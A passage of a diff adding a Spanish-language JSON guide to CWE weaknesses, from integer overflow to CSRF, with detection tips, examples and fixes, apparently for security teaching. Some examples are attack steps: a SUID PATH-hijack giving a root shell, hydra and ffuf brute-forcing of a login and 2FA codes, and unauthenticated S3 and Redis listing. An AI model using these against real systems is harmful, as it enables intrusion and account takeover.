+    "ejemplo": "Descripción típica en NVD (CWE-189):\n«Desbordamiento de entero en la función X de Biblioteca Y anterior a 3.0 permite\ncausar una denegación de servicio o ejecutar código mediante un fichero manipulado»\n\nEl CWE concreto suele ser CWE-190 (desbordamiento de entero),\ny el impacto, CWE-787 (escritura fuera de límites).",
+    "como_arreglarlo": [
+      "Comprobar los rangos antes de operar (por ejemplo, __builtin_mul_overflow en GCC/Clang).",
+      "Usar tipos adecuados al dato (size_t para tamaños) y evitar mezclar con y sin signo.",
+      "Validar todos los valores numéricos que llegan de fuera.",
+      "Al analizar el CVE, identificar el CWE concreto (CWE-190, CWE-191, CWE-369, CWE-681...)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-190",
+      "CWE-119",
+      "CWE-787"
+    ]
+  },
+  {
+    "id": "CWE-190",
+    "nombre": "Desbordamiento de enteros",
+    "nombre_en": "Integer Overflow or Wraparound",
+    "resumen": "Un cálculo con enteros supera el máximo del tipo y el resultado «da la vuelta» a un valor pequeño o negativo.",
+    "que_es": "Los enteros tienen un tamaño fijo; si una suma o multiplicación supera el máximo, el valor se trunca y vuelve a empezar (o queda negativo en tipos con signo). Es muy peligroso cuando ese resultado se usa para reservar memoria o comprobar límites: el programa reserva un búfer pequeño y luego copia muchos datos en él. También aparece en lógica de negocio (saldos, cantidades) y en contratos inteligentes. Suele acabar en escritura fuera de límites y ejecución de código, o en saltarse comprobaciones.",
+    "como_reconocerlo": [
+      "Cálculos de tamaño del tipo n * sizeof(x) o a + b con valores que vienen del usuario.",
+      "Probar valores límite: 0, -1, 2147483647, 2147483648, 4294967295, 0xFFFFFFFF.",
+      "En aplicaciones web, cantidades enormes que hacen que el total salga negativo o cero.",
+      "Avisos de UBSan (signed integer overflow) durante fuzzing."
+    ],
+    "ejemplo": "uint32_t n = leer_uint32(cabecera);          // controlado por el atacante\nuint32_t tam = n * 16;                        // n = 0x10000001 → tam = 16\nstruct item *items = malloc(tam);\nfor (uint32_t i = 0; i < n; i++)\n    leer_item(&items[i]);                     // escribe muy fuera de los 16 bytes",
+    "como_arreglarlo": [
+      "Comprobar antes de operar que el resultado cabe (n > MAX / 16 → error) o usar funciones con comprobación de desbordamiento.",
+      "Usar tipos suficientemente grandes y sin signo para tamaños (size_t) y no mezclar con y sin signo.",
+      "Validar rangos de los valores de entrada.",
+      "En lenguajes que lo permitan, usar aritmética comprobada (checked_mul en Rust, Math.multiplyExact en Java)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-787",
+      "CWE-119",
+      "CWE-189",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-200",
+    "nombre": "Exposición de información sensible",
+    "nombre_en": "Exposure of Sensitive Information to an Unauthorized Actor",
+    "resumen": "La aplicación deja ver datos sensibles a quien no debería tener acceso a ellos.",
+    "que_es": "Es una debilidad amplia: el sistema revela información que no debería, como datos personales, credenciales, tokens, rutas internas, versiones exactas o código fuente. Puede venir de respuestas de API que devuelven más campos de los necesarios, ficheros olvidados en el servidor (.git, .env, copias .bak), mensajes de error o diferencias de respuesta que revelan si un usuario existe. A veces el impacto es directo (contraseñas, datos de clientes) y otras veces da al atacante la pieza que necesita para el siguiente paso. Muchos CVE de categorías concretas (CWE-209, CWE-532) cuelgan de esta.",
+    "como_reconocerlo": [
+      "Revisar las respuestas JSON completas en Burp: campos ocultos en la interfaz (hash de contraseña, tokens, emails de otros).",
+      "Buscar ficheros expuestos: /.git/HEAD, /.env, /backup.zip, /config.php.bak, /server-status, /actuator.",
+      "Comparar respuestas de login o recuperación de contraseña para usuarios que existen y que no.",
+      "Mirar cabeceras (Server, X-Powered-By) y comentarios HTML con versiones, rutas o credenciales."
+    ],
+    "ejemplo": "GET /api/usuarios/42\n{\n  \"id\": 42,\n  \"nombre\": \"Ana\",\n  \"email\": \"ana@example.com\",\n  \"hash_password\": \"$2b$12$Kc1...\",\n  \"token_reset\": \"9f8c2d...\"\n}\n# La web solo muestra el nombre, pero la API devuelve todo",
+    "como_arreglarlo": [
+      "Devolver solo los campos necesarios con DTO o serializadores explícitos, nunca el objeto entero de la base de datos.",
+      "Revisar qué se publica en el servidor web y bloquear ficheros y rutas de desarrollo (.git, .env, copias).",
+      "Dar respuestas genéricas cuando revelar un detalle ayuda al atacante (login, recuperación de contraseña).",
+      "Clasificar los datos sensibles y aplicar control de acceso a cada uno."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-209",
+      "CWE-532",
+      "CWE-639",
+      "CWE-284"
+    ]
+  },
+  {
+    "id": "CWE-209",
+    "nombre": "Mensajes de error con información sensible",
+    "nombre_en": "Generation of Error Message Containing Sensitive Information",
+    "resumen": "Los mensajes de error muestran detalles internos útiles para un atacante.",
+    "que_es": "Cuando algo falla, la aplicación muestra el error completo al usuario: trazas de pila, consultas SQL, rutas del servidor, versiones de componentes o incluso credenciales. Pasa por dejar activado el modo de depuración en producción o por devolver la excepción tal cual. Esta información facilita mucho otros ataques: confirma una inyección SQL, revela la estructura de la base de datos o la tecnología exacta para buscar CVE. Por sí sola suele tener impacto bajo, pero es muy útil en la fase de reconocimiento.",
+    "como_reconocerlo": [
+      "Provocar errores enviando tipos incorrectos, caracteres especiales, parámetros vacíos o rutas inexistentes.",
+      "Buscar trazas de pila (Traceback, at com.empresa..., Stack trace) y páginas de depuración de frameworks (Django DEBUG, Laravel Ignition, Werkzeug).",
+      "Revisar si los errores muestran consultas SQL, rutas absolutas o versiones.",
+      "En la configuración, DEBUG=True, display_errors=On o customErrors mode=\"Off\"."
+    ],
+    "ejemplo": "GET /usuario?id=1'\n\nHTTP/1.1 500 Internal Server Error\njava.sql.SQLSyntaxErrorException: You have an error in your SQL syntax;\ncheck the manual that corresponds to your MySQL server version for the\nright syntax to use near ''1''' at line 1\n    at com.empresa.dao.UsuarioDAO.buscar(UsuarioDAO.java:57)",
+    "como_arreglarlo": [
+      "Desactivar el modo de depuración y los errores detallados en producción.",
+      "Mostrar al usuario un mensaje genérico con un identificador, y guardar el detalle en los logs del servidor.",
+      "Centralizar el manejo de excepciones para que ninguna llegue sin filtrar a la respuesta.",
+      "Revisar que los logs con el detalle tampoco sean accesibles desde fuera."
+    ],
+    "owasp": "A04:2021 – Diseño inseguro",
+    "relacionados": [
+      "CWE-200",
+      "CWE-532",
+      "CWE-754",
+      "CWE-89"
+    ]
+  },
+  {
+    "id": "CWE-254",
+    "nombre": "Funciones de seguridad (categoría 7PK)",
+    "nombre_en": "7PK - Security Features",
+    "resumen": "Categoría antigua para fallos en los mecanismos de seguridad: autenticación, control de acceso, criptografía y privilegios.",
+    "que_es": "Es una categoría amplia y antigua de MITRE que viene de la taxonomía «Seven Pernicious Kingdoms» (7PK). Agrupa los fallos en las propias funciones de seguridad del software: autenticación, gestión de privilegios, control de acceso, criptografía y gestión de contraseñas. NVD la asignó a CVE antiguos cuando no estaba claro qué mecanismo concreto fallaba. MITRE no permite usarla para clasificar vulnerabilidades nuevas, así que hay que leer la descripción del CVE para saber cuál es el problema real. El impacto va desde saltarse el login hasta descifrar datos protegidos.",
+    "como_reconocerlo": [
+      "La descripción del CVE habla de «bypass», «weak», «security restrictions» o de un mecanismo de protección que no funciona.",
+      "El fallo afecta al login, a la gestión de permisos, al cifrado o al almacenamiento de contraseñas.",
+      "El parche cambia la lógica de una comprobación de seguridad, no un fallo de memoria ni de inyección.",
+      "Al reproducirlo, se consigue algo que una función de seguridad debería haber impedido."
+    ],
+    "ejemplo": "Descripción típica en NVD (CWE-254):\n«Producto X anterior a 4.2 no aplica correctamente las restricciones de seguridad,\nlo que permite a atacantes remotos saltarse la autenticación...»\n\nLo que hay debajo suele ser algo más concreto:\nCWE-287 (autenticación), CWE-284 (control de acceso), CWE-327 (criptografía)",
+    "como_arreglarlo": [
+      "No implementar mecanismos de seguridad propios: usar bibliotecas y frameworks probados.",
+      "Probar las funciones de seguridad con casos negativos (qué pasa si falta el token, si caduca, si se manipula).",
+      "Hacer revisión de código específica de autenticación, autorización y criptografía.",
+      "Al analizar el CVE, identificar el CWE concreto (CWE-287, CWE-284, CWE-310, CWE-798...)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-287",
+      "CWE-284",
+      "CWE-310",
+      "CWE-798"
+    ]
+  },
+  {
+    "id": "CWE-264",
+    "nombre": "Permisos, privilegios y control de acceso (categoría)",
+    "nombre_en": "Permissions, Privileges, and Access Controls",
+    "resumen": "Categoría antigua para fallos en la gestión de permisos, privilegios y control de acceso.",
+    "que_es": "Es una categoría amplia y antigua de MITRE que agrupa todo lo relacionado con quién puede hacer qué: permisos de ficheros, gestión de privilegios, comprobaciones de autorización y separación entre usuarios. NVD la usó muchísimo en CVE anteriores a 2016, así que aparece en buena parte de las vulnerabilidades antiguas de escalada de privilegios. MITRE no permite usarla para clasificar vulnerabilidades nuevas, porque no indica el fallo exacto. Según el caso, un atacante puede acceder a datos de otros usuarios, ejecutar funciones de administrador o pasar de usuario normal a root o SYSTEM.",
+    "como_reconocerlo": [
+      "La descripción del CVE dice «gain privileges», «bypass intended access restrictions» o «insecure permissions».",
+      "El fallo permite hacer algo con un usuario que no debería tener ese permiso.",
+      "En sistemas locales: ficheros o servicios con permisos demasiado abiertos, binarios SUID, servicios de Windows modificables.",
+      "En web: funciones de administración o datos de otros usuarios accesibles con una cuenta normal."
+    ],
+    "ejemplo": "Descripción típica en NVD (CWE-264):\n«Producto X anterior a 2.3 no restringe correctamente el acceso a la función de\nexportación, lo que permite a usuarios autenticados obtener datos de otros usuarios»\n\nClasificación moderna: CWE-862 (falta de autorización) o CWE-639 (IDOR).\nSi habla de permisos de ficheros: CWE-732.",
+    "como_arreglarlo": [
+      "Aplicar el principio de mínimo privilegio a usuarios, servicios y ficheros.",
+      "Centralizar las comprobaciones de autorización y denegar por defecto.",
+      "Revisar periódicamente permisos de ficheros, servicios y roles.",
+      "Al analizar el CVE, identificar el CWE concreto (CWE-284, CWE-269, CWE-732, CWE-862, CWE-863)."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-284",
+      "CWE-269",
+      "CWE-732",
+      "CWE-862"
+    ]
+  },
+  {
+    "id": "CWE-269",
+    "nombre": "Gestión incorrecta de privilegios",
+    "nombre_en": "Improper Privilege Management",
+    "resumen": "El software asigna, mantiene o suelta mal los privilegios, y un usuario acaba con más permisos de los que debería.",
+    "que_es": "El programa no controla bien con qué privilegios se ejecuta cada acción: no suelta los privilegios elevados cuando ya no los necesita, los hereda a procesos hijos o permite que un usuario se asigne un rol superior. Es típico de binarios SUID, servicios que corren como root o SYSTEM y paneles donde un usuario puede cambiar su propio rol. El resultado es una escalada de privilegios: de usuario normal a administrador en una aplicación, o de usuario local a root en un sistema. Es uno de los objetivos habituales en las máquinas de CTF.",
+    "como_reconocerlo": [
+      "Binarios SUID o capabilities poco habituales (find / -perm -4000, getcap -r /) y servicios que corren como root sin necesidad.",
+      "Programas privilegiados que ejecutan otros programas sin ruta absoluta o que dependen de variables de entorno del usuario.",
+      "En aplicaciones web, roles o permisos que el usuario puede modificar en su propio perfil o en el registro.",
+      "Reglas de sudo demasiado amplias (sudo -l) con programas que permiten abrir una shell (consultar GTFOBins)."
+    ],
+    "ejemplo": "// Binario SUID de root para hacer copias de seguridad\nint main(void) {\n    setuid(0);\n    system(\"tar czf /backup/home.tgz /home\");   // tar sin ruta absoluta\n}\n\n$ printf '#!/bin/sh\\n/bin/sh\\n' > /tmp/tar && chmod +x /tmp/tar\n$ PATH=/tmp:$PATH ./backup\n# whoami\nroot",
+    "como_arreglarlo": [
+      "Ejecutar con los privilegios mínimos y soltarlos en cuanto no se necesiten (y comprobar que se han soltado).",
+      "En programas privilegiados, usar rutas absolutas, limpiar el entorno y no llamar a la shell.",
+      "No dejar que el usuario controle su propio rol: asignarlo solo desde el servidor con permisos de administrador.",
+      "Revisar sudoers, SUID y capabilities, y quitar los que no hagan falta."
+    ],
+    "owasp": "A04:2021 – Diseño inseguro",
+    "relacionados": [
+      "CWE-284",
+      "CWE-732",
+      "CWE-264",
+      "CWE-862"
+    ]
+  },
+  {
+    "id": "CWE-284",
+    "nombre": "Control de acceso incorrecto",
+    "nombre_en": "Improper Access Control",
+    "resumen": "El sistema no limita bien quién puede acceder a un recurso o hacer una acción.",
+    "que_es": "Es la debilidad general del control de acceso: el producto no restringe, o restringe mal, el acceso a un recurso para quien no tiene permiso. Engloba la falta de autenticación, la falta de autorización, la autorización incorrecta y los permisos mal asignados. Aparece en aplicaciones, APIs, servicios de red y almacenamiento en la nube (buckets, bases de datos expuestas). El atacante accede a datos o funciones que deberían estar protegidos. MITRE recomienda usar un CWE más concreto siempre que se pueda.",
+    "como_reconocerlo": [
+      "Recursos accesibles sin credenciales: buckets en la nube, bases de datos (Redis, MongoDB, Elasticsearch) o paneles sin login.",
+      "Repetir peticiones de un usuario con privilegios usando la sesión de otro con menos (o sin sesión) y comparar.",
+      "Probar métodos HTTP distintos (GET, POST, PUT, DELETE) en la misma ruta.",
+      "Revisar si el control se hace solo en el cliente (botones ocultos, rutas que no aparecen en el menú)."
+    ],
+    "ejemplo": "# Bucket de copias de seguridad con lectura pública\n$ aws s3 ls s3://empresa-backups --no-sign-request\n2024-03-01 02:00:12   48213790 clientes.sql.gz\n\n# Redis expuesto sin autenticación\n$ redis-cli -h 10.0.0.5 KEYS '*'",
+    "como_arreglarlo": [
+      "Denegar por defecto y conceder solo los accesos necesarios.",
+      "Hacer las comprobaciones de acceso en el servidor, en un punto central y en cada petición.",
+      "Revisar la configuración de servicios en la nube y de red para que nada quede expuesto sin autenticación.",
+      "Probar el control de acceso con varias cuentas de distintos roles como parte de las pruebas."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-862",
+      "CWE-863",
+      "CWE-287",
+      "CWE-732"
+    ]
+  },
+  {
+    "id": "CWE-287",
+    "nombre": "Autenticación incorrecta",
+    "nombre_en": "Improper Authentication",
+    "resumen": "El sistema no comprueba bien que el usuario es quien dice ser.",
+    "que_es": "La aplicación acepta una identidad sin verificarla correctamente: confía en datos que controla el cliente, valida mal las credenciales o los tokens, o tiene caminos donde la comprobación falla. Ejemplos típicos son cookies como admin=true, JWT aceptados sin verificar la firma o con el algoritmo none, comparaciones de contraseña mal hechas y flujos de login que se pueden saltar. El atacante entra como otro usuario, a menudo como administrador, sin conocer su contraseña. Es una de las debilidades con más impacto en bug bounty.",
+    "como_reconocerlo": [
+      "Cookies, parámetros o cabeceras que indican la identidad o el rol en claro (user=, role=, isAdmin=).",
+      "JWT: probar alg none, firma eliminada, claves débiles (hashcat -m 16500) o confusión RS256/HS256.",
+      "Saltarse pasos del flujo de login o del 2FA yendo directamente a la página de después.",
+      "Respuestas de login que se pueden manipular (cambiar «success»: false por true en Burp y ver si la app sigue)."
+    ],
+    "ejemplo": "# El servidor decide quién eres según una cookie que controla el cliente\nif request.cookies.get('autenticado') == 'si':\n    return panel(usuario=request.cookies.get('usuario'))\n\n# El atacante solo tiene que enviar:\nCookie: autenticado=si; usuario=admin",
+    "como_arreglarlo": [
+      "Usar mecanismos de autenticación del framework o estándares probados (sesiones de servidor, OIDC) en lugar de inventarlos.",
+      "Verificar siempre firma, algoritmo, emisor y caducidad de los tokens con una biblioteca mantenida.",
+      "Guardar la identidad en el servidor (sesión) y no en datos modificables por el cliente.",
+      "Añadir autenticación multifactor en cuentas sensibles."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-306",
+      "CWE-288",
+      "CWE-307",
+      "CWE-384"
+    ]
+  },
+  {
+    "id": "CWE-288",
+    "nombre": "Bypass de autenticación por ruta o canal alternativo",
+    "nombre_en": "Authentication Bypass Using an Alternate Path or Channel",
+    "resumen": "La autenticación se exige por la vía principal, pero existe otra ruta o canal que da acceso sin ella.",
+    "que_es": "El producto protege con login la entrada principal, pero se puede llegar a la misma funcionalidad por otro camino que no pasa por la comprobación: una API antigua, una ruta alternativa, un puerto de administración, un canal de depuración o una versión móvil. Pasa cuando la autenticación se aplica ruta a ruta en lugar de en un punto central, o cuando se confía en que el acceso viene «de dentro» (localhost, red interna). El atacante accede a funciones protegidas sin credenciales o se salta el segundo factor.",
+    "como_reconocerlo": [
+      "Versiones alternativas de la misma ruta: /api/v1/ frente a /api/v2/, extensiones (.json, .xml), rutas con mayúsculas o barras dobles.",
+      "Cabeceras que simulan acceso interno: X-Forwarded-For: 127.0.0.1, X-Real-IP, X-Original-URL.",
+      "Comparar el login web con el de la app móvil o una API: a veces una exige 2FA y la otra no.",
+      "Puertos o servicios de administración secundarios (consolas de gestión, telnet, depuración) sin la misma protección."
+    ],
+    "ejemplo": "GET /admin/panel            → 302 Location: /login\nGET /admin/panel.json       → 200 OK (mismo controlador, sin filtro)\n\nOtro caso típico:\nPOST /login          → pide código 2FA\nPOST /api/v1/login   → devuelve el token directamente con usuario y contraseña",
+    "como_arreglarlo": [
+      "Aplicar la autenticación en un punto central (middleware) que cubra todas las rutas y canales.",
+      "Retirar las APIs y versiones antiguas, o protegerlas igual que las nuevas.",
+      "No confiar en cabeceras como X-Forwarded-For para decidir si una petición es interna.",
+      "Inventariar los puntos de entrada (puertos, APIs, apps) y probarlos todos."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-287",
+      "CWE-306",
+      "CWE-863"
+    ]
+  },
+  {
+    "id": "CWE-295",
+    "nombre": "Validación incorrecta de certificados",
+    "nombre_en": "Improper Certificate Validation",
+    "resumen": "El cliente no comprueba bien el certificado TLS del servidor y acepta conexiones de un impostor.",
+    "que_es": "Al establecer una conexión TLS, el programa no verifica correctamente el certificado: acepta cualquiera, no comprueba que lo firma una autoridad de confianza, no mira si ha caducado o no compara el nombre del host. Suele pasar al desactivar la verificación «para que funcione» durante el desarrollo y olvidarlo después. Un atacante en posición de intermediario (Wi-Fi pública, red comprometida, ARP spoofing) puede presentar su propio certificado y leer o modificar todo el tráfico, incluidas credenciales y actualizaciones de software.",
+    "como_reconocerlo": [
+      "Interceptar el tráfico con Burp o mitmproxy sin instalar su certificado de CA: si la app sigue funcionando, no valida.",
+      "En el código, verify=False, CURLOPT_SSL_VERIFYPEER = 0, rejectUnauthorized: false, InsecureSkipVerify: true.",
+      "TrustManager o HostnameVerifier personalizados que aceptan todo (Java/Android).",
+      "Apps móviles que ignoran errores de certificado en WebView (onReceivedSslError con handler.proceed())."
+    ],
+    "ejemplo": "# Python\nrequests.get('https://api.pagos.example/cobro', verify=False)\n\n// Java: TrustManager que acepta cualquier certificado\npublic void checkServerTrusted(X509Certificate[] cadena, String tipo) { }\n\n// Node.js\nhttps.request({ host: 'api.example', rejectUnauthorized: false })",
+    "como_arreglarlo": [
+      "Dejar activada la verificación por defecto de la biblioteca TLS y no desactivarla nunca en producción.",
+      "En entornos de prueba, añadir la CA interna al almacén de confianza en lugar de desactivar la validación.",
+      "Comprobar también el nombre del host y, en apps sensibles, usar certificate pinning.",
+      "Añadir pruebas automáticas que verifiquen que una conexión con certificado no válido falla."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-327",
+      "CWE-310",
+      "CWE-287"
+    ]
+  },
+  {
+    "id": "CWE-306",
+    "nombre": "Falta de autenticación en función crítica",
+    "nombre_en": "Missing Authentication for Critical Functionality",
+    "resumen": "Una función importante (administración, configuración, borrado) se puede usar sin identificarse.",
+    "que_es": "El producto ofrece una funcionalidad que debería exigir identidad, como cambiar la configuración, crear usuarios, reiniciar un servicio o descargar datos, pero no pide ningún tipo de autenticación. Es muy común en dispositivos IoT, APIs internas expuestas por error y consolas de gestión. El atacante solo necesita conocer o adivinar la ruta. Según la función, puede tomar el control del dispositivo, crear una cuenta de administrador o ejecutar código.",
+    "como_reconocerlo": [
+      "Repetir peticiones de administración quitando las cookies y cabeceras de autenticación.",
+      "Descubrir endpoints con ffuf, gobuster o leyendo el JavaScript y la documentación de la API (swagger.json, openapi.json).",
+      "En firmware o código, rutas registradas sin el middleware o decorador de autenticación.",
+      "Servicios de gestión en puertos poco habituales que responden sin pedir credenciales."
+    ],
+    "ejemplo": "POST /api/v1/config/reset HTTP/1.1\nHost: camara.local\nContent-Type: application/json\n\n{\"admin_password\": \"nueva\"}\n\nHTTP/1.1 200 OK    ← sin cookie, sin token, sin nada",
+    "como_arreglarlo": [
+      "Exigir autenticación por defecto en todas las rutas y abrir solo las públicas de forma explícita.",
+      "Proteger las funciones críticas con reautenticación o un segundo factor.",
+      "No exponer interfaces de administración a Internet; limitarlas por red o VPN.",
+      "Incluir en las pruebas una comprobación de cada endpoint sin credenciales."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-287",
+      "CWE-862",
+      "CWE-288",
+      "CWE-284"
+    ]
+  },
+  {
+    "id": "CWE-307",
+    "nombre": "Sin límite de intentos de autenticación",
+    "nombre_en": "Improper Restriction of Excessive Authentication Attempts",
+    "resumen": "El sistema permite probar contraseñas o códigos sin límite, lo que facilita la fuerza bruta.",
+    "que_es": "El login, la verificación de códigos (2FA, OTP por SMS, enlaces de recuperación) o cualquier comprobación de un secreto no limita el número de intentos. Un atacante puede automatizar miles de pruebas con diccionarios de contraseñas o recorrer todos los códigos posibles. Un código de 4 a 6 cifras sin límite se adivina en minutos u horas. Permite tomar cuentas con contraseñas débiles o saltarse el segundo factor.",
+    "como_reconocerlo": [
+      "Mandar muchas peticiones de login seguidas (Burp Intruder, ffuf, hydra) y ver si llega un bloqueo, un CAPTCHA o un retardo.",
+      "Probar si el límite se salta cambiando de IP (X-Forwarded-For), de mayúsculas en el usuario o metiendo varias contraseñas en una petición JSON.",
+      "Revisar los endpoints de verificación de 2FA y de códigos de recuperación, no solo el login.",
+      "Comprobar si el límite es por sesión: pedir una sesión nueva puede reiniciarlo."
+    ],
+    "ejemplo": "# Fuerza bruta del login con hydra\nhydra -l admin -P rockyou.txt victima.example https-post-form \"/login:user=^USER^&pass=^PASS^:F=incorrecta\"\n\n# Código 2FA de 4 cifras: solo 10 000 posibilidades\nffuf -u https://victima.example/2fa -X POST -d \"codigo=FUZZ\" -w codigos.txt -fr \"incorrecto\"   # codigos.txt: 0000-9999",
+    "como_arreglarlo": [
+      "Limitar intentos por cuenta y por origen, con retardos crecientes o bloqueos temporales.",
+      "Añadir CAPTCHA o comprobaciones adicionales tras varios fallos.",
+      "Hacer que los códigos de un solo uso caduquen pronto y se invaliden tras pocos intentos fallidos.",
+      "Registrar y alertar los picos de intentos fallidos."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-287",
+      "CWE-521",
+      "CWE-770"
+    ]
+  },
+  {
+    "id": "CWE-310",
+    "nombre": "Problemas criptográficos (categoría)",
+    "nombre_en": "Cryptographic Issues",
+    "resumen": "Categoría antigua para fallos en el uso de criptografía: algoritmos débiles, claves malas, aleatoriedad insuficiente.",
+    "que_es": "Es una categoría amplia y antigua de MITRE que agrupa los fallos relacionados con criptografía: algoritmos rotos, claves cortas o reutilizadas, números aleatorios predecibles, falta de cifrado o validación incorrecta de certificados y firmas. NVD la asignó a muchísimos CVE antiguos de TLS, VPN y bibliotecas criptográficas (por ejemplo, los de SSLv3 o RC4). MITRE no permite usarla para clasificar vulnerabilidades nuevas, así que hay que leer la descripción para saber cuál es el fallo concreto. Según el caso, el atacante puede descifrar tráfico, falsificar firmas o adivinar tokens.",
+    "como_reconocerlo": [
+      "La descripción del CVE menciona algoritmos (MD5, SHA-1, RC4, DES), protocolos (SSLv3, TLS 1.0) o «weak random».",
+      "testssl.sh o sslscan marcan protocolos o cifrados débiles en el servicio.",
+      "En el código, primitivas criptográficas usadas a mano, claves fijas o random() para generar tokens.",
+      "El parche cambia un algoritmo, la longitud de una clave o la fuente de aleatoriedad."
+    ],
+    "ejemplo": "Descripción típica en NVD (CWE-310):\n«El protocolo SSL 3.0 usado en Producto X utiliza relleno CBC no determinista,\nlo que facilita a atacantes intermedios obtener datos en claro (ataque POODLE)»\n\nClasificación moderna: CWE-327 (algoritmo roto o inseguro).",
+    "como_arreglarlo": [
+      "Usar bibliotecas criptográficas de alto nivel (libsodium, Tink, cryptography) en lugar de primitivas sueltas.",
+      "Desactivar protocolos y cifrados antiguos (SSLv3, TLS 1.0/1.1, RC4, 3DES).",
+      "Generar claves y tokens con un generador criptográfico (secrets, os.urandom, SecureRandom).",
+      "Al analizar el CVE, identificar el CWE concreto (CWE-327, CWE-328, CWE-295, CWE-330, CWE-916)."
+    ],
+    "owasp": "A02:2021 – Fallos criptográficos",
+    "relacionados": [
+      "CWE-327",
+      "CWE-328",
+      "CWE-295",
+      "CWE-916"
+    ]
+  },
+  {
+    "id": "CWE-327",
+    "nombre": "Algoritmo criptográfico roto o inseguro",
+    "nombre_en": "Use of a Broken or Risky Cryptographic Algorithm",
+    "resumen": "Se usa un algoritmo de cifrado o un modo de operación que ya no se considera seguro.",
+    "que_es": "El software protege datos con algoritmos o protocolos que tienen ataques conocidos: DES, 3DES, RC4, MD5 o SHA-1 para firmas, RSA sin relleno o con claves cortas, el modo ECB, SSLv3 o TLS 1.0. También entra aquí inventar un cifrado propio. Suele pasar por código antiguo, compatibilidad con sistemas viejos o desconocimiento. El atacante puede descifrar datos, falsificar firmas o manipular mensajes cifrados sin conocer la clave.",
+    "como_reconocerlo": [
+      "En el código, nombres como DES, RC4, MD5, SHA1, ECB, PKCS1v1.5 en firmas nuevas o un XOR «casero».",
+      "Con testssl.sh, sslscan o nmap --script ssl-enum-ciphers, protocolos o cifrados antiguos aceptados por el servidor.",
+      "En cifrado por bloques, patrones repetidos en el texto cifrado (síntoma típico de ECB).",
+      "Claves RSA de menos de 2048 bits o curvas elípticas no estándar."
+    ],
+    "ejemplo": "from Crypto.Cipher import DES\nfrom Crypto.Util.Padding import pad\n\ncifrador = DES.new(clave, DES.MODE_ECB)        # DES: clave de 56 bits, se rompe por fuerza bruta\ncifrado = cifrador.encrypt(pad(datos, 8))     # ECB: bloques iguales → cifrado igual\n\n# Con ECB, dos bloques de 8 bytes idénticos en el original producen dos\n# bloques idénticos en el cifrado y se puede reordenar o copiar bloques.",
+    "como_arreglarlo": [
+      "Usar algoritmos actuales: AES-GCM o ChaCha20-Poly1305 para cifrar, SHA-256 o superior para hashes, Ed25519 o RSA-PSS para firmar.",
+      "Usar bibliotecas de alto nivel que elijan modos y parámetros seguros por defecto.",
+      "Configurar TLS 1.2 como mínimo, preferiblemente TLS 1.3.",
+      "Inventariar el uso de criptografía para poder cambiar de algoritmo cuando haga falta."
+    ],
+    "owasp": "A02:2021 – Fallos criptográficos",
+    "relacionados": [
+      "CWE-328",
+      "CWE-310",
+      "CWE-916",
+      "CWE-295"
+    ]
+  },
+  {
+    "id": "CWE-328",
+    "nombre": "Hash débil",
+    "nombre_en": "Use of Weak Hash",
+    "resumen": "Se usa una función hash que no resiste ataques de colisión o de preimagen, como MD5 o SHA-1.",
+    "que_es": "El software usa un algoritmo de hash cuyas propiedades de seguridad están rotas para proteger la integridad o la autenticidad de algo: firmas, verificación de ficheros, identificadores o comprobación de datos. Con MD5 se pueden generar colisiones en segundos y con SHA-1 ya se han demostrado colisiones prácticas. Si el hash se usa para decidir si un fichero o un certificado es legítimo, el atacante puede fabricar uno malicioso con el mismo hash. Cuando el hash se usa para contraseñas, el problema concreto suele ser CWE-916.",
+    "como_reconocerlo": [
+      "En el código, md5(), sha1(), MessageDigest.getInstance(\"MD5\") o CRC32 usado como control de seguridad.",
+      "Firmas de ficheros, tokens o certificados basados en MD5 o SHA-1.",
+      "Hashes de 32 caracteres hexadecimales (MD5) o 40 (SHA-1) en respuestas, cookies o bases de datos.",
+      "Comprobaciones de integridad de actualizaciones o descargas que solo usan MD5."
+    ],
+    "ejemplo": "# Verificación de integridad de una actualización\nif hashlib.md5(fichero).hexdigest() == md5_publicado:\n    instalar(fichero)\n\n# Con colisiones de prefijo elegido (por ejemplo, con HashClash), quien pueda\n# influir en el fichero legítimo puede fabricar otro distinto con el mismo MD5.",
+    "como_arreglarlo": [
+      "Usar SHA-256, SHA-3 o BLAKE2/BLAKE3 para integridad.",
+      "Para autenticidad, usar firmas digitales o HMAC-SHA256, no un hash solo.",
+      "Para contraseñas, usar funciones específicas (Argon2id, bcrypt, scrypt).",
+      "Retirar MD5 y SHA-1 de firmas y certificados."
+    ],
+    "owasp": "A02:2021 – Fallos criptográficos",
+    "relacionados": [
+      "CWE-327",
+      "CWE-916",
+      "CWE-310"
+    ]
+  },
+  {
+    "id": "CWE-352",
+    "nombre": "Cross-site request forgery (CSRF)",
+    "nombre_en": "Cross-Site Request Forgery",
+    "resumen": "Una web maliciosa hace que el navegador de la víctima envíe peticiones a otra web donde tiene la sesión iniciada.",
+    "que_es": "El navegador adjunta automáticamente las cookies de un sitio a las peticiones que van hacia él, aunque las provoque otra web. Si la aplicación no comprueba que la petición viene de su propia interfaz (con un token anti-CSRF o con cookies SameSite adecuadas), un atacante puede preparar una página que envíe un formulario en nombre de la víctima. Así consigue cambiar el email o la contraseña, hacer transferencias o cambiar la configuración, sin ver la respuesta. Los navegadores modernos aplican SameSite=Lax por defecto, lo que reduce el problema, pero no lo elimina.",
+    "como_reconocerlo": [
+      "Acciones que cambian estado sin token anti-CSRF, o con un token que el servidor no comprueba (quitarlo o vaciarlo y ver si funciona).",
+      "Cookies de sesión con SameSite=None, o acciones que cambian estado con GET (ahí SameSite=Lax no protege).",
+      "Probar a cambiar el método (POST a GET) o el Content-Type (JSON a formulario) y ver si la acción se acepta.",
